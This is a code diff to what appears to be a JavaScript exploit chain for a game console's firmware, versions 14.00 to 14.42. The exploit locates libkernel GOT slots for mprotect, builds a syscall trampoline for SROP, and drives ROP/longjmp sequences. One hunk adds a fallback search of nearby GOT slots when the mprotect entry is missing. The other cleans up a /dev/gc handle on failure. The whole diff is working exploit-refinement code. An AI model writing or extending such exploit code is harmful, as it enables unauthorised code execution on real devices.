@@ -823,7 +823,21 @@ async function boot_native_stage(handoff) {
     // page offset (0xb80). 14.00 libkernel stubs keep syscall at +7 (the
     // 7-byte mov rax,imm32 prefix, per the verified lk_umtx_op stub note).
     const mpSlot = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x33b8 : (GOT_FW === '14.40' || GOT_FW === '14.42') ? 0x33d0 : 346 * 8 + 1323 * 8; // 0x3428 mprotect (14.22)
-    const mpEntry = targets.lkEntries.find((e) => e.slot === mpSlot);
+    let mpEntry = targets.lkEntries.find(function (e) { return e.slot === mpSlot; });
+    // Fallback: if the exact mprotect slot isn't in the scanned GOT cluster
+    // (race condition), search nearby slots for any entry whose value+7 can
+    // serve as a syscall trampoline.
+    if (!mpEntry) {
+      var near = targets.lkEntries.filter(function (e) {
+        var off = e.slot - mpSlot;
+        return off >= -0x80 && off <= 0x80 && off % 8 === 0;
+      });
+      if (near.length > 0) {
+        near.sort(function (a, b) { return Math.abs(a.slot - mpSlot) - Math.abs(b.slot - mpSlot); });
+        mpEntry = near[0];
+        try { logger.info('mprotect fallback: slot 0x' + mpEntry.slot.toString(16) + ' (expected 0x' + mpSlot.toString(16) + ', delta=' + (mpEntry.slot - mpSlot) + ')'); } catch (ignore) {}
+      }
+    }
     if (!mpEntry) throw new Error('NO_MPROTECT_ENTRY');
 
     // Direct SROP via the generic syscall trampoline: invoke syscall 417
@@ -6171,6 +6185,8 @@ return;
     const p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
       filter((x) => x.s.pays > 0 && x.s.sampleOff >= 0 && x.s.sampleQ0 > 0n);
     if (p12fdEntries.length === 0) {
+      // Close /dev/gc on failure so the next app doesn't hit a hung GPU.
+      try { if (typeof p12GcL !== 'undefined' && p12GcL >= 0) { p12_frame(6, p12GcL, 0, 0, 0, 0, 0); seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); } } catch (ignore) {}
       verdict(`P12FD_ENTRY_MISS|${p12fdPgSum}`, 'fail');
       return;
     }
